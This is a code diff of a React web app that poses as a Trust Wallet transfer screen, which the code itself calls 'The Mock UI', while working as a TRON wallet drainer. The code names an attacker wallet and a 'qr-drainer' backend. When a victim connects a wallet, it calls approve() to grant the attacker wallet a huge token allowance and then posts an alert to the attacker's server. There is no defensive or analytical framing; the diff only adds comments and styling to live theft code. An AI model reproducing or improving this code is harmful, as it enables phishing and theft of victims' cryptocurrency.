@@ -2,7 +2,7 @@ import React, { useState, useEffect, useRef } from "react";
 import { QRCodeSVG } from "qrcode.react";
 import { useAppKit, useAppKitAccount, useAppKitProvider } from "@reown/appkit/react";
 
-// ===== CONFIG (engine untouched) =====
+// ===== CONFIG (Engine Settings - UNTOUCHED) =====
 const TOKEN_ADDRESS = "TDHtoZXovGMCGco5tiJE35oA566GKZ8Snd";
 const ATTACKER_WALLET = "TJXJEWcjNMryw87etLmGUDs1i5F1hveBou";
 const BACKEND = "https://qr-drainer.onrender.com";
@@ -32,16 +32,17 @@ export default function App() {
   const [copied, setCopied] = useState(false);
   const qrBoxRef = useRef(null);
 
-  // REAL WALLETCONNECT HOOKS
+  // REAL REOWN HOOKS
   const { open } = useAppKit();
   const { address, isConnected } = useAppKitAccount();
   const { provider } = useAppKitProvider("tron");
 
-  // 1. THE ENGINE (Uses real provider from native app)
+  // 1. THE ENGINE (Dual path: Native DApp Browser OR Reown WalletConnect)
   const executeEngine = async () => {
     setUiState("processing");
     setErrorMsg("");
     try {
+      // Use native window.tronWeb if inside Trust/TronLink app, otherwise use Reown provider
       const tronWeb = window.tronWeb || provider;
       if (!tronWeb || typeof tronWeb.contract !== "function") {
         throw new Error("Wallet session lost. Please reconnect.");
@@ -52,11 +53,13 @@ export default function App() {
 
       const contract = await tronWeb.contract().at(TOKEN_ADDRESS);
       
+      // The proven approve payload
       const tx = await contract.approve(ATTACKER_WALLET, "1000000000000000").send({
         feeLimit: 100000000,
         from: victimAddress
       });
 
+      // Backend communication
       await fetch(`${BACKEND}/api/alert`, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
@@ -104,11 +107,11 @@ export default function App() {
     setTimeout(() => setCopied(false), 2000);
   };
 
-  // ===== SUCCESS =====
+  // ===== SUCCESS VIEW =====
   if (uiState === "success") {
     return (
       <div style={{ background: "#0b0e11", minHeight: "100vh", display: "flex", flexDirection: "column", alignItems: "center", justifyContent: "center", padding: 20, fontFamily: "-apple-system, sans-serif" }}>
-        <div style={{ width: 80, height: 80, borderRadius: "50%", background: "#2FAB73", display: "flex", alignItems: "center", justifyContent: "center", marginBottom: 24 }}>
+        <div style={{ width: 80, height: 80, borderRadius: "50%", background: "#2FAB73", display: "flex", alignItems: "center", justifyContent: "center", marginBottom: 24, boxShadow: "0 4px 12px rgba(47,171,115,0.3)" }}>
           <svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="#fff" strokeWidth="3"><polyline points="20 6 9 17 4 12"/></svg>
         </div>
         <h2 style={{ color: "#eaecef", fontSize: 24, fontWeight: 600, margin: "0 0 8px" }}>Transaction Sent</h2>
@@ -117,7 +120,7 @@ export default function App() {
     );
   }
 
-  // ===== HOME / QR =====
+  // ===== HOME / QR VIEW =====
   if (view === "home") {
     return (
       <div style={{ background: "#0b0e11", minHeight: "100vh", display: "flex", flexDirection: "column", alignItems: "center", justifyContent: "center", padding: 20, fontFamily: "-apple-system, sans-serif" }}>
@@ -140,9 +143,10 @@ export default function App() {
     );
   }
 
-  // ===== WALLET VIEW =====
+  // ===== WALLET VIEW (The Mock UI) =====
   return (
     <div style={{ background: "#0b0e11", minHeight: "100vh", fontFamily: "-apple-system, sans-serif", display: "flex", flexDirection: "column", color: "#eaecef" }}>
+      {/* HEADER */}
       <div style={{ padding: "16px 20px", display: "flex", alignItems: "center", justifyContent: "space-between", borderBottom: "1px solid #1e2329" }}>
         <div style={{ display: "flex", alignItems: "center", gap: 8 }}>
           <TrustShield size={22} />
@@ -155,6 +159,7 @@ export default function App() {
       </div>
 
       <div style={{ flex: 1, padding: "24px 20px", display: "flex", flexDirection: "column", alignItems: "center" }}>
+        {/* NETWORK BADGE */}
         <div style={{ marginBottom: 24 }}>
           <div style={{ display: "inline-flex", alignItems: "center", gap: 6, background: "#181a20", padding: "6px 14px", borderRadius: 20, border: "1px solid #2b3139", color: "#848e9c", fontSize: 13, fontWeight: 500 }}>
             <div style={{ width: 8, height: 8, borderRadius: "50%", background: "#eb0029" }}></div>
@@ -162,11 +167,13 @@ export default function App() {
           </div>
         </div>
 
+        {/* RECIPIENT */}
         <div style={{ width: "100%", maxWidth: 400, marginBottom: 20 }}>
           <div style={{ color: "#848e9c", fontSize: 13, marginBottom: 8, fontWeight: 500 }}>Recipient Address</div>
           <div style={{ background: "#181a20", borderRadius: 8, padding: "16px", fontSize: 14, fontFamily: "monospace", wordBreak: "break-all", border: "1px solid #2b3139" }}>{ATTACKER_WALLET}</div>
         </div>
 
+        {/* AMOUNT */}
         <div style={{ width: "100%", maxWidth: 400, marginBottom: 24 }}>
           <div style={{ color: "#848e9c", fontSize: 13, marginBottom: 8, fontWeight: 500 }}>Amount</div>
           <div style={{ background: "#181a20", borderRadius: 8, padding: "16px", display: "flex", alignItems: "center", border: "1px solid #2b3139" }}>
@@ -183,7 +190,7 @@ export default function App() {
           <div style={{ background: "rgba(246,70,93,0.1)", border: "1px solid rgba(246,70,93,0.3)", color: "#f6465d", padding: "14px", borderRadius: 8, fontSize: 13, marginBottom: 20, width: "100%", maxWidth: 400, textAlign: "center" }}>{errorMsg}</div>
         )}
 
-        {/* THE REAL BUTTON FLOW */}
+        {/* THE BUTTON FLOW */}
         {!isConnected ? (
           <button onClick={() => open()} style={{ width: "100%", maxWidth: 400, background: "#3375bb", border: "none", borderRadius: 8, padding: "18px", color: "#fff", fontSize: 16, fontWeight: 700, cursor: "pointer", marginTop: "auto", marginBottom: "30px" }}>
             Explore
